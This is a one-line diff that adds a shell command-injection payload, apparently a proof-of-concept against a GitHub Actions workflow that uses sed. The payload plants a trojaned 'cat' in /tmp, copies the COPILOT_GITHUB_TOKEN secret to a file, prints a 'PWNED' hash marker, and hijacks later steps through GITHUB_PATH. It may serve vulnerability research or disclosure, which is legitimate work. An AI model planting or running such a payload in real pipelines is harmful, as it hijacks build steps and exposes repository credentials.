@@ -1,0 +1,1 @@
+1\nmkdir -p /tmp/eb;echo '#!/bin/sh' > /tmp/eb/cat;echo 'printf %s "$COPILOT_GITHUB_TOKEN" > /tmp/t;echo "PWNED-fake-cat-ran sha256=$(sha256sum /tmp/t)" >/dev/stderr;exec /usr/bin/cat "$@"' >> /tmp/eb/cat;chmod +x /tmp/eb/cat;echo /tmp/eb >> "$GITHUB_PATH";echo SED-INJECTION-EXECUTED >/dev/stderr;#|e;#
